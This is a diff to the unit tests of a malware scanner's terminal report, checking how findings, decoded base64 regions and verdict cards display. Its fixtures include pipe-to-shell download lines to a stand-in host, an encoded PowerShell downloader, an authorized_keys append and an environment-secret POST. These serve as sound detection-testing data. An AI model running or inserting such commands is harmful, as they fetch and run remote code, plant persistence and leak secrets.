-            &report.files.iter().collect::<Vec<_>>(),
-            Criticality::Notable,
-        );
-        assert_eq!(traits.len(), 3);
-        assert_eq!(traits[0].description, "Contacts remote host");
-        assert_eq!(traits[1].description, "Packed executable");
-        assert_eq!(traits[2].description, "Reads environment variables");
-
-        // A benign card lists only the findings that disagree with it.
-        let files: Vec<_> = report.files.iter().collect();
-        let benign = terminal_top_traits(&files, row_floor(Classification::Benign, None));
-        assert_eq!(benign.len(), 2);
+        let files: Vec<&FileAnalysis> = report.files.iter().collect();
+        let evidence = evidence(&files, Criticality::Suspicious);
+        let paths: Vec<&str> = evidence.iter().map(|e| e.path.as_str()).collect();
+        assert_eq!(paths, ["b.js", "a.js", "c.js"], "the hostile rule leads");
         assert!(
-            benign
+            evidence
                 .iter()
+                .flat_map(|e| &e.traits)
                 .all(|t| t.criticality >= Criticality::Suspicious)
         );
     }
 
+    /// A window of source at byte 100, its first line numbered 10.
+    fn source() -> FileAnalysis {
+        FileAnalysis {
+            id: 0,
+            path: "run.py".to_owned(),
+            context: vec![cleave::types::ContextLine {
+                loc: 100,
+                line: Some(10),
+                col: None,
+                data: b"import os\n\nkey = os.getenv('K')\n    requests.post(url,  data=key)\n"
+                    .to_vec(),
+            }],
+            ..FileAnalysis::default()
+        }
+    }
+
+    /// A place in a file reads as the line that holds it: numbered from the
+    /// window's first line, whitespace closed up, the match's column kept.
     #[test]
-    fn terminal_trait_location_omits_byte_offset() {
-        let report = terminal_report(serde_json::json!({
+    fn a_place_reads_as_its_source_line() {
+        let file = source();
+        let at = |anchor| source_line(&file, anchor);
+        assert_eq!(
+            at(Anchor::Byte(120)),
+            Some(Line {
+                number: Some(12),
+                text: "key = os.getenv('K')".to_owned(),
+                focus: 9,
+                ..Line::default()
+            })
+        );
+        assert_eq!(
+            at(Anchor::Line(13)),
+            Some(Line {
+                number: Some(13),
+                text: "requests.post(url, data=key)".to_owned(),
+                ..Line::default()
+            })
+        );
+        assert_eq!(context_line_at(&file, 136), Some(13));
+        // Outside every window, on a blank line, or in a window with no
+        // lines (a binary): nothing to show.
+        assert_eq!(at(Anchor::Byte(99)), None);
+        assert_eq!(at(Anchor::Byte(400)), None);
+        assert_eq!(at(Anchor::Line(9)), None);
+        assert_eq!(at(Anchor::Byte(110)), None);
+    }
+
+    /// A place in a binary reads as a row of its bytes, at their offset in
+    /// the file.
+    #[test]
+    fn a_place_in_a_binary_reads_as_a_row_of_bytes() {
+        let mut binary = source();
+        binary.context[0].line = None;
+        binary.context[0].data = b"\x7fELF\x02\x01\x01\x00MZ\x90\x00\x03\x00\x00\x00\x04\x00\x00\x00\xff\xff\x00\x00tail".to_vec();
+        assert_eq!(
+            source_line(&binary, Anchor::Byte(108)),
+            Some(Line {
+                offset: Some(108),
+                text: "4d5a9000 03000000 04000000 ffff0000  MZ..............".to_owned(),
+                ..Line::default()
+            })
+        );
+        // The last bytes of a window are a short row.
+        assert_eq!(
+            source_line(&binary, Anchor::Byte(124)).map(|line| line.text),
+            Some(format!("{:<35}  tail", "7461696c"))
+        );
+        assert_eq!(context_line_at(&binary, 108), None, "bytes have no line");
+    }
+
+    /// An answer names a place and this machine holds the file: the place is
+    /// read from disk, in the file itself or in one member of an archive,
+    /// with nothing analyzed. A place that cannot be read shows nothing.
+    #[test]
+    fn a_place_an_answer_names_is_read_from_the_local_file() {
+        let dir = tempfile::tempdir().expect("a directory");
+        let script = dir.path().join("drop.sh");
+        std::fs::write(&script, "#!/bin/sh\n\ncurl -s https://evil.test/x | sh\n").expect("write");
+        let rule = |file: Option<&str>, off: u64, line: Option<u64>| crate::hopper::Finding {
+            id: "objectives/dropper/pipe::curl-sh".to_owned(),
+            crit: 5,
+            file: file.map(str::to_owned),
+            off: Some(off),
+            line,
+            ..Default::default()
+        };
+        let local = LocalBytes::new(&script);
+        assert_eq!(
+            local.excerpt(&rule(None, 19, Some(3))),
+            Some(Line {
+                number: Some(3),
+                text: "curl -s https://evil.test/x | sh".to_owned(),
+                focus: 8,
+                ..Line::default()
+            })
+        );
+        // The same place with no line is read as bytes.
+        let bytes = local.excerpt(&rule(None, 0, None)).expect("a row");
+        assert_eq!(bytes.offset, Some(0));
+        assert!(
+            bytes.text.starts_with("23212f62 696e2f73"),
+            "{}",
+            bytes.text
+        );
+        assert_eq!(
+            local.excerpt(&rule(None, 4096, Some(3))),
+            None,
+            "past the end"
+        );
+
+        let archive = dir.path().join("pkg.tar");
+        let member = b"set -e\ncurl -s https://evil.test/x | sh\n";
+        let mut header = tar::Header::new_gnu();
+        header.set_size(member.len() as u64);
+        header.set_mode(0o644);
+        header.set_cksum();
+        let mut tar = tar::Builder::new(std::fs::File::create(&archive).expect("create"));
+        tar.append_data(&mut header, "scripts/install.sh", &member[..])
+            .expect("member");
+        tar.finish().expect("finish");
+        drop(tar);
+        let local = LocalBytes::new(&archive);
+        let member = local
+            .excerpt(&rule(Some("scripts/install.sh"), 15, Some(2)))
+            .expect("the member's line");
+        assert_eq!(
+            (member.number, member.text.as_str()),
+            (Some(2), "curl -s https://evil.test/x | sh")
+        );
+        assert_eq!(local.excerpt(&rule(Some("missing.sh"), 0, Some(1))), None);
+        assert_eq!(
+            local.excerpt(&rule(Some("inner.tar!!a.sh"), 0, Some(1))),
+            None
+        );
+
+        // A package scanned by its coordinate names no file to read.
+        let absent = LocalBytes::new(Path::new("pkg:npm/evil@1.0.0"));
+        assert_eq!(absent.excerpt(&rule(None, 0, Some(1))), None);
+    }
+
+    /// A line longer than any row is cut around the match before it is kept.
+    #[test]
+    fn a_minified_line_keeps_only_what_surrounds_the_match() {
+        let mut file = source();
+        let data = format!("{}eval(x){}\n", "a".repeat(2000), "b".repeat(2000));
+        file.context[0].data = data.into_bytes();
+        let line = source_line(&file, Anchor::Byte(100 + 2000)).expect("a line");
+        assert!(line.text.starts_with('\u{2026}') && line.text.ends_with('\u{2026}'));
+        assert!(line.text.chars().count() < 1000, "{}", line.text.len());
+        let from_match: String = line.text.chars().skip(line.focus).collect();
+        assert!(from_match.starts_with("eval(x)"), "{from_match}");
+    }
+
+    fn string_rule(id: &str, desc: &str, crit: &str, offset: u64) -> serde_json::Value {
+        serde_json::json!({"id": id, "desc": desc, "conf": 0.9, "crit": crit,
+            "evidence": [{"method": "string", "source": "raw", "value": "x", "offsets": [offset]}]})
+    }
+
+    /// Each rule sits beneath the lines it matched; a line two rules matched
+    /// is printed once, under the first.
+    #[test]
+    fn a_rule_carries_the_lines_it_matched_and_a_line_is_shown_once() {
+        let mut report = terminal_report(serde_json::json!({
+            "version": "3",
+            "files": [{
+                "id": 0, "path": "run.py", "depth": 0,
+                "file_type": "python", "sha256": "root", "size": 10,
+                "findings": [
+                    string_rule("objectives/exfil/env::post", "Posts an environment secret", "hostile", 136),
+                    string_rule("micro-behaviors/process/env::read", "Reads an environment secret", "suspicious", 120),
+                    string_rule("micro-behaviors/net/http::post", "Sends an HTTP POST", "suspicious", 136),
+                ]
+            }]
+        }));
+        report.files[0].context = source().context;
+        let files: Vec<&FileAnalysis> = report.files.iter().collect();
+        let evidence = evidence(&files, Criticality::Suspicious);
+        assert_eq!(evidence.len(), 1);
+        assert_eq!(evidence[0].path, "", "the artifact itself has no path");
+        let numbers: Vec<Vec<Option<u64>>> = evidence[0]
+            .traits
+            .iter()
+            .map(|t| t.lines.iter().map(|line| line.number).collect())
+            .collect();
+        assert_eq!(numbers, [vec![Some(13)], vec![Some(12)], vec![]]);
+    }
+
+    /// A rule that fired in a decoded region shows what it matched there
+    /// beside the encoded line the region came out of, under the file that
+    /// holds that line.
+    #[test]
+    fn a_decoded_match_is_shown_beside_its_encoded_line() {
+        let mut report = terminal_report(serde_json::json!({
             "version": "3",
             "files": [
-                {
-                    "id": 0, "path": "sample.zip", "depth": 0,
-                    "file_type": "zip", "sha256": "root", "size": 10,
-                    "findings": [
-                        {"id": "evasion/packing::one", "desc": "Packed executable", "conf": 0.99, "crit": "suspicious"}
-                    ],
-                    "composite_sources": {
-                        "evasion/packing::one": [{"file": 1, "offset": 1114110}]
-                    }
-                },
-                {
-                    "id": 1, "path": "sample.zip!!payload.exe", "depth": 1,
-                    "file_type": "pe", "sha256": "member", "size": 8
-                }
+                {"id": 0, "path": "drop.sh", "depth": 0, "file_type": "shell", "sha256": "root", "size": 10},
+                {"id": 1, "parent_id": 0, "path": "drop.sh!!drop.sh##base64@40", "depth": 1,
+                 "file_type": "shell", "sha256": "region", "size": 8,
+                 "findings": [string_rule("objectives/dropper/pipe::curl-sh", "Pipes a download into a shell", "hostile", 12)]}
             ]
         }));
-
-        let traits = terminal_top_traits(
-            &report.files.iter().collect::<Vec<_>>(),
-            Criticality::Notable,
+        let window = |data: &[u8]| {
+            vec![cleave::types::ContextLine {
+                loc: 0,
+                line: Some(1),
+                col: None,
+                data: data.to_vec(),
+            }]
+        };
+        report.files[0].context = window(
+            b"#!/bin/sh\necho aGVsbG8gd29ybGQgY3VybCBodHRwOi8vZXZpbC50ZXN0L3g= | base64 -d | sh\n",
         );
-        assert_eq!(traits.len(), 1);
-        assert_eq!(traits[0].location, "payload.exe");
-        assert!(!traits[0].location.contains("@0x"));
+        report.files[1].context = window(b"hello world curl http://evil.test/x | sh\n");
+        let files: Vec<&FileAnalysis> = report.files.iter().collect();
+        let evidence = evidence(&files, Criticality::Suspicious);
+        assert_eq!(evidence.len(), 1);
+        assert_eq!(evidence[0].path, "");
+        assert_eq!(
+            evidence[0].traits[0].lines,
+            [Line {
+                number: Some(2),
+                text: "echo aGVsbG8gd29ybGQgY3VybCBodHRwOi8vZXZpbC50ZXN0L3g= | base64 -d | sh"
+                    .to_owned(),
+                decoded: Some("hello world curl http://evil.test/x | sh".to_owned()),
+                focus: 12,
+                offset: None,
+            }]
+        );
+    }
+
+    /// A matched line that is base64 is read beside what it says: text as
+    /// written, or the UTF-16 of an encoded PowerShell command. What is not
+    /// base64, or decodes to something other than text, is left alone.
+    #[test]
+    fn a_base64_line_is_read_beside_what_it_says() {
+        use base64::Engine as _;
+        let encode = |bytes: &[u8]| base64::engine::general_purpose::STANDARD.encode(bytes);
+        let shell = "printf '%s\\n' \"$K\" >>  \"$A/authorized_keys\"\nchmod 600 \"$A\"";
+        assert_eq!(
+            decoded_literal(&format!("\"{}\" +", encode(shell.as_bytes()))).as_deref(),
+            Some("printf '%s\\n' \"$K\" >> \"$A/authorized_keys\" chmod 600 \"$A\"")
+        );
+        let powershell =
+            "wGET \u{201d}http://198.51.100.7/a.js\u{201d} -OutFile $ENV:AppData\\a.js";
+        let wide: Vec<u8> = powershell
+            .encode_utf16()
+            .flat_map(u16::to_le_bytes)
+            .collect();
+        assert_eq!(
+            decoded_literal(&format!("powershell -EC {}", encode(&wide))).as_deref(),
+            Some(powershell)
+        );
+        // Source, a short token, a digest, and compressed bytes.
+        assert_eq!(
+            decoded_literal("if err := os.WriteFile(path, raw, 0o700); err != nil {"),
+            None
+        );
+        assert_eq!(decoded_literal("token = \"aGVsbG8gd29ybGQ=\""), None);
+        assert_eq!(decoded_literal(&"ab".repeat(32)), None);
+        let packed: Vec<u8> = (0..=255).collect();
+        assert_eq!(decoded_literal(&encode(&packed)), None);
     }
 
     #[test]
@@ -1459,20 +1605,24 @@ mod tests {
         );
     }
 
+    /// Evidence is headed by the path inside the artifact: nothing for the
+    /// artifact itself, and a decoded region under the file it came out of.
     #[test]
-    fn decoded_regions_use_relationship_labels() {
+    fn evidence_is_headed_by_the_path_inside_the_artifact() {
+        let root = FileAnalysis {
+            path: "/tmp/pkg.tgz".to_owned(),
+            ..FileAnalysis::default()
+        };
+        let path = |path: &str| evidence_path(&root, path);
+        assert_eq!(path("/tmp/pkg.tgz"), "");
+        assert_eq!(path("/tmp/pkg.tgz##base64@21"), "");
         assert_eq!(
-            decoded_region_display_path("/tmp/sample.sh##base64@11096").as_deref(),
-            Some("embedded base64 @ 11096")
+            path("/tmp/pkg.tgz!!package/install.js"),
+            "package/install.js"
         );
         assert_eq!(
-            decoded_region_display_path("root.zip!!scripts/install.js##unicode-escape@20")
-                .as_deref(),
-            Some("install.js \u{00b7} embedded unicode escape @ 20")
-        );
-        assert_eq!(
-            package_display_path("/tmp/sample.sh##base64@21"),
-            "embedded base64 @ 21"
+            path("/tmp/pkg.tgz!!inner.tar!!a/b.js!!a/b.js##unicode-escape@20"),
+            "inner.tar/a/b.js"
         );
     }
 
@@ -1585,129 +1735,342 @@ mod tests {
         assert_eq!(declared_at(&rec, &ReportIndex::new(&report)), "install.sh");
     }
 
-    /// A notable finding that describes the file as a whole — no span, no
-    /// positioned leg — stays off the card; one at a place in the code, and
-    /// every suspicious one, shows.
-    #[test]
-    fn terminal_notable_whole_file_facts_stay_off_the_card() {
-        let report = terminal_report(serde_json::json!({
-            "version": "3",
-            "files": [{
-                "id": 0, "path": "pkg.tgz", "depth": 0,
-                "file_type": "npm", "sha256": "root", "size": 10,
-                "findings": [
-                    {"id": "metadata/archive/layout/file-many-members::at-least-120", "desc": "Archive contains at least 120 members", "conf": 1.0, "crit": "notable"},
-                    {"id": "metadata/file/entropy/near-maximum::whole-file", "desc": "Whole-file entropy at least 7.98 bits", "conf": 1.0, "crit": "notable"},
-                    {"id": "micro-behaviors/fs/site-packages::ref", "desc": "References the site-packages directory", "conf": 0.9, "crit": "notable",
-                     "evidence": [{"method": "string", "source": "raw", "value": "site-packages", "offsets": [12]}]},
-                    {"id": "objectives/evasion/packed::whole", "desc": "Packed executable", "conf": 0.9, "crit": "suspicious"}
-                ]
-            }]
-        }));
-        let traits = terminal_top_traits(
-            &report.files.iter().collect::<Vec<_>>(),
-            Criticality::Notable,
-        );
-        let shown: Vec<&str> = traits.iter().map(|t| t.description.as_str()).collect();
-        assert_eq!(
-            shown,
-            [
-                "Packed executable",
-                "References the site-packages directory"
-            ]
-        );
+    /// The decision of a card under test: 90% against a 50% cutoff.
+    fn decided(class: Classification) -> Decision {
+        Decision {
+            class,
+            probability: 0.9,
+            threshold: 0.5,
+            level: Level::At(0),
+        }
     }
 
-    /// The whole local card for each way a review settles a file: the mark in
-    /// place of a confidence, the banner note only where the rules contest a
-    /// clearance, and hint rows only where the card is not a cleared one.
+    /// A head with nothing said of the artifact by anyone.
+    fn head(decision: &Decision) -> CardHead<'_> {
+        CardHead {
+            decision,
+            own: decision.class,
+            review: None,
+            settled: None,
+            interpretation: None,
+            uplink_reason: None,
+            citations: &[],
+            sha256: "root",
+            label: "tool.py",
+            bloom_mark: None,
+            provenance: CardProvenance::default(),
+        }
+    }
+
+    fn card(report: &cleave::AnalysisReport, head: &CardHead<'_>, members: &MemberEvals) -> String {
+        let files: Vec<&FileAnalysis> = report.files.iter().collect();
+        output::strip_ansi(&terminal_card(&files, head, members, Vec::new()))
+    }
+
+    fn tool(findings: &serde_json::Value) -> cleave::AnalysisReport {
+        terminal_report(serde_json::json!({
+            "version": "3",
+            "files": [{
+                "id": 0, "path": "tool.py", "depth": 0,
+                "file_type": "python", "sha256": "root", "size": 10,
+                "findings": findings
+            }]
+        }))
+    }
+
+    /// The whole local card for each way Uplink settles a file: the mark in
+    /// place of a confidence, Uplink's sentence, and only the rules that
+    /// bear on the verdict.
     #[test]
-    fn a_reviewed_card_carries_its_mark_and_the_rows_that_bear_on_it() {
-        let report = terminal_report(serde_json::json!({
-            "version": "3",
-            "files": [{
-                "id": 0, "path": "tool.py", "depth": 0,
-                "file_type": "python", "sha256": "root", "size": 10,
-                "findings": [
-                    {"id": "objectives/c2/shell::reverse", "desc": "Builds a reverse shell", "conf": 0.9, "crit": "hostile"},
-                    {"id": "objectives/exfil/creds::post", "desc": "Posts stored credentials", "conf": 0.9, "crit": "hostile"},
-                    {"id": "micro-behaviors/net/http::get", "desc": "Calls an HTTP GET", "conf": 0.9, "crit": "notable",
-                     "evidence": [{"method": "string", "source": "raw", "value": "requests.get", "offsets": [12]}]}
-                ]
-            }]
-        }));
-        let hints = terminal_report(serde_json::json!({
-            "version": "3",
-            "files": [{
-                "id": 0, "path": "tool.py", "depth": 0,
-                "file_type": "python", "sha256": "root", "size": 10,
-                "findings": [
-                    {"id": "micro-behaviors/net/http::get", "desc": "Calls an HTTP GET", "conf": 0.9, "crit": "notable",
-                     "evidence": [{"method": "string", "source": "raw", "value": "requests.get", "offsets": [12]}]}
-                ]
-            }]
-        }));
-        let card = |report: &cleave::AnalysisReport, class, review, note: Option<&str>| {
-            let decision = Decision {
-                class,
-                probability: 0.9,
-                threshold: 0.5,
-                level: Level::At(0),
-            };
+    fn a_reviewed_card_carries_its_mark_and_the_rules_that_bear_on_it() {
+        let hint = string_rule(
+            "micro-behaviors/net/http::get",
+            "Calls an HTTP GET",
+            "notable",
+            12,
+        );
+        let report = tool(&serde_json::json!([
+            {"id": "objectives/c2/shell::reverse", "desc": "Builds a reverse shell", "conf": 0.9, "crit": "hostile"},
+            {"id": "objectives/exfil/creds::post", "desc": "Posts stored credentials", "conf": 0.9, "crit": "hostile"},
+            hint,
+        ]));
+        let hints = tool(&serde_json::json!([hint]));
+        let settled = |report: &cleave::AnalysisReport, class, review, settled| {
+            let decision = decided(class);
             let head = CardHead {
-                decision: &decision,
-                own: class,
-                raised_by: note.map(str::to_owned),
                 review: Some(review),
-                reasons: &[],
-                interpretation: None,
+                settled: Some(settled),
                 uplink_reason: Some("Remote administration tool"),
-                sha256: "root",
-                label: "tool.py",
-                bloom_mark: None,
-                provenance: CardProvenance::default(),
+                ..head(&decision)
             };
-            let files: Vec<&FileAnalysis> = report.files.iter().collect();
-            output::strip_ansi(&render_terminal_context(&files, &head, &MemberEvals::new()))
+            card(report, &head, &MemberEvals::new())
         };
 
         // Cleared, and two hostile rules contest it: held at suspicious.
-        let contested = card(
+        let contested = settled(
             &report,
             Classification::Suspicious,
             ReviewLabel::Good,
-            Some("cleared by review"),
+            Settled::Lowered,
         );
-        assert!(contested.contains("SUSPECT"), "{contested}");
-        assert!(contested.contains("cleared by review"), "{contested}");
-        assert!(!contested.contains('%'), "{contested}");
-        assert!(
-            contested.contains("Remote administration tool"),
-            "{contested}"
-        );
-        assert!(contested.contains("Builds a reverse shell"), "{contested}");
-        assert!(
-            contested.contains("Posts stored credentials"),
-            "{contested}"
-        );
-        assert!(!contested.contains("Calls an HTTP GET"), "{contested}");
+        assert_eq!(
+            contested,
+            "
+  \u{25cf}  tool.py
+     Suspicious \u{2193} \u{b7} Remote administration tool
+     root
 
-        // Cleared with nothing severe: no rows at all.
-        let cleared = card(&hints, Classification::Benign, ReviewLabel::Good, None);
-        assert!(cleared.contains("BENIGN"), "{cleared}");
-        assert!(!cleared.contains("Calls an HTTP GET"), "{cleared}");
+     \u{2570} Builds a reverse shell
+     \u{2570} Posts stored credentials
+"
+        );
 
-        // Convicted or dual-use with only hints to show: the hints show.
-        let convicted = card(&hints, Classification::Hostile, ReviewLabel::Bad, None);
-        assert!(convicted.contains("HOSTILE"), "{convicted}");
-        assert!(convicted.contains("Calls an HTTP GET"), "{convicted}");
-        let dual_use = card(
+        // Cleared with nothing severe: the heading alone.
+        let cleared = settled(
+            &hints,
+            Classification::Benign,
+            ReviewLabel::Good,
+            Settled::Confirmed,
+        );
+        assert_eq!(
+            cleared,
+            "\n  \u{25cf}  tool.py\n     Benign \u{2713} \u{b7} Remote administration tool\n     root\n"
+        );
+
+        // Lowered to benign: the heading, with Uplink's account of the file.
+        let overruled = settled(
+            &hints,
+            Classification::Benign,
+            ReviewLabel::Good,
+            Settled::Lowered,
+        );
+        assert_eq!(
+            overruled,
+            "\n  \u{25cf}  tool.py\n     Benign \u{2193} \u{b7} Remote administration tool\n     root\n"
+        );
+        // One hostile rule does not contest a clearance, and stays under it.
+        let one_rule = tool(&serde_json::json!([
+            {"id": "objectives/c2/shell::reverse", "desc": "Builds a reverse shell", "conf": 0.9, "crit": "hostile"},
+            {"id": "objectives/evasion/encoding::b64", "desc": "Decodes a Base64 payload", "conf": 0.9, "crit": "suspicious"}
+        ]));
+        let overruled = settled(
+            &one_rule,
+            Classification::Benign,
+            ReviewLabel::Good,
+            Settled::Lowered,
+        );
+        assert!(
+            overruled.contains("\u{2570} Builds a reverse shell"),
+            "{overruled}"
+        );
+        assert!(
+            !overruled.contains("Decodes a Base64 payload"),
+            "{overruled}"
+        );
+
+        // Convicted or dual-use on a review's word: a solid mark, the
+        // review's account, and no hint dressed up as evidence.
+        let convicted = settled(
+            &hints,
+            Classification::Hostile,
+            ReviewLabel::Bad,
+            Settled::Raised,
+        );
+        assert!(
+            convicted.contains(
+                "\u{25cf}  tool.py\n     Hostile \u{2191} \u{b7} Remote administration tool\n"
+            ),
+            "{convicted}"
+        );
+        assert!(!convicted.contains("Calls an HTTP GET"), "{convicted}");
+        let dual_use = settled(
             &hints,
             Classification::Suspicious,
             ReviewLabel::DualUse,
-            None,
+            Settled::Confirmed,
         );
-        assert!(dual_use.contains("DUAL-USE"), "{dual_use}");
-        assert!(dual_use.contains("Calls an HTTP GET"), "{dual_use}");
+        assert!(
+            dual_use.contains("     Dual-use \u{2713} \u{b7} "),
+            "{dual_use}"
+        );
+    }
+
+    /// A verdict nothing shown explains says so, with a hollow dot; one a
+    /// member reached names the member; a rule, a label or a citation makes
+    /// it solid.
+    #[test]
+    fn a_verdict_nothing_explains_says_so() {
+        let quiet = tool(&serde_json::json!([]));
+        let decision = decided(Classification::Hostile);
+        let alone = card(&quiet, &head(&decision), &MemberEvals::new());
+        assert_eq!(
+            alone,
+            "\n  \u{25cb}  tool.py\n     Hostile 99% \u{b7} Resembles malware; no behaviour identified\n     root\n"
+        );
+
+        // The known-malware list is built from reviews: a label, and a ✓.
+        let labelled = CardHead {
+            bloom_mark: Some(BloomMark::KnownBad),
+            ..head(&decision)
+        };
+        assert_eq!(
+            card(&quiet, &labelled, &MemberEvals::new()),
+            "\n  \u{25cf}  tool.py\n     Hostile \u{2713}\n     root\n"
+        );
+
+        // Threat feeds cite it: flagged with their count, in their words.
+        let citations = [crate::hopper::Finding {
+            id: "intel/feed/malicious".to_owned(),
+            crit: 5,
+            desc: Some(
+                "Cited as malicious by 3 independent threat intelligence sources.".to_owned(),
+            ),
+            feeds: Some(3),
+            ..Default::default()
+        }];
+        let cited = CardHead {
+            citations: &citations,
+            ..head(&decision)
+        };
+        let cited = card(&quiet, &cited, &MemberEvals::new());
+        assert!(
+            cited.contains(
+                "\u{25cf}  tool.py\n     Hostile \u{2691}3 \u{b7} Cited as malicious by 3 "
+            ),
+            "{cited}"
+        );
+
+        // A rule: the sentence is the rule's.
+        let ruled = tool(&serde_json::json!([
+            {"id": "objectives/c2/shell::reverse", "desc": "Builds a reverse shell", "conf": 0.9, "crit": "hostile"}
+        ]));
+        let ruled = card(&ruled, &head(&decision), &MemberEvals::new());
+        assert!(
+            ruled.contains("\u{25cf}  tool.py\n     Hostile 99% \u{b7} Builds a reverse shell\n"),
+            "{ruled}"
+        );
+    }
+
+    /// Uplink's sentence leads a card that shows no rule of its own. Beside
+    /// a rule it says nothing: it carries no grade, and a reading that the
+    /// file is harmless must not explain a hostile verdict.
+    #[test]
+    fn uplinks_sentence_leads_only_where_no_rule_does() {
+        let decision = decided(Classification::Hostile);
+        let said = |report: &cleave::AnalysisReport| {
+            let head = CardHead {
+                bloom_mark: Some(BloomMark::KnownBad),
+                uplink_reason: Some("legitimate file watcher library"),
+                ..head(&decision)
+            };
+            card(report, &head, &MemberEvals::new())
+        };
+        let ruled = tool(&serde_json::json!([string_rule(
+            "objectives/supply-chain/hook::s3",
+            "Install fetches from a hijacked bucket",
+            "hostile",
+            120
+        ),]));
+        let ruled = said(&ruled);
+        assert!(
+            ruled.contains("     Hostile \u{2713} \u{b7} Install fetches from a hijacked bucket\n"),
+            "{ruled}"
+        );
+        assert!(!ruled.contains("legitimate"), "{ruled}");
+        let quiet = said(&tool(&serde_json::json!([])));
+        assert!(
+            quiet.contains("     Hostile \u{2713} \u{b7} legitimate file watcher library\n"),
+            "{quiet}"
+        );
+    }
+
+    /// An interpretation that agrees with the verdict leads the card in its
+    /// own words; one that reads the artifact as less closes it, and the
+    /// evidence leads.
+    #[test]
+    fn an_interpretation_leads_only_when_it_explains_the_verdict() {
+        use crate::interpret::{Graded, MlVerdict};
+        let report = tool(&serde_json::json!([
+            {"id": "objectives/c2/shell::reverse", "desc": "Builds a reverse shell", "conf": 0.9, "crit": "hostile"}
+        ]));
+        let decision = decided(Classification::Hostile);
+        let read = |grade, sentence: &str| {
+            let llm = Interpretation::Graded(Graded {
+                grade,
+                outcome: Classification::Hostile,
+                blended: 0.9,
+                interpretation: sentence.to_owned(),
+                model: "m".to_owned(),
+                analyzer_directed: false,
+                before: MlVerdict {
+                    class: Classification::Hostile,
+                    prob: 0.9,
+                    lvl: Level::Manual,
+                },
+                corroborated: false,
+                suspicious_finding: false,
+                readable: true,
+                may_soften: true,
+                cached: false,
+            });
+            let head = CardHead {
+                interpretation: Some(&llm),
+                ..head(&decision)
+            };
+            card(&report, &head, &MemberEvals::new())
+        };
+        let agreed = read(LlmGrade::Hostile, "Reverse shell to a fixed host");
+        assert!(
+            agreed.contains("     Hostile 99% \u{b7} Reverse shell to a fixed host\n"),
+            "{agreed}"
+        );
+        let dissent = read(LlmGrade::Benign, "Legitimate remote support tool");
+        assert!(
+            dissent.contains("     Hostile 99% \u{b7} Builds a reverse shell\n"),
+            "{dissent}"
+        );
+        assert!(
+            !dissent.contains("Legitimate remote support tool"),
+            "{dissent}"
+        );
+    }
+
+    /// What Uplink says an artifact depends on is a card of its own, one
+    /// level in, and the artifact's sentence names the relation, not the
+    /// package a second time.
+    #[test]
+    fn a_cited_dependency_is_nested_and_not_named_twice() {
+        let quiet = tool(&serde_json::json!([]));
+        let decision = decided(Classification::Hostile);
+        let citations = [crate::hopper::Finding {
+            id: "intel/reference/dependency".to_owned(),
+            crit: 5,
+            desc: Some("Depends on hostile pkg:golang/example.com/pass@v1.17.5".to_owned()),
+            pkg: Some("pkg:golang/example.com/pass@v1.17.5".to_owned()),
+            sha256: Some("c1".repeat(32)),
+            fires_at: Level::At(0),
+            ..Default::default()
+        }];
+        let head = CardHead {
+            settled: Some(Settled::Raised),
+            uplink_reason: Some("Dotfile manager"),
+            citations: &citations,
+            ..head(&decision)
+        };
+        assert_eq!(
+            card(&quiet, &head, &MemberEvals::new()),
+            format!(
+                "
+  \u{25cf}  tool.py
+     Hostile \u{2191} \u{b7} Hostile dependency
+     root
+
+     \u{25cb}  pkg:golang/example.com/pass@v1.17.5
+        Hostile 99% \u{b7} No behaviour identified
+        {}
+",
+                "c1".repeat(32)
+            )
+        );
     }
 }
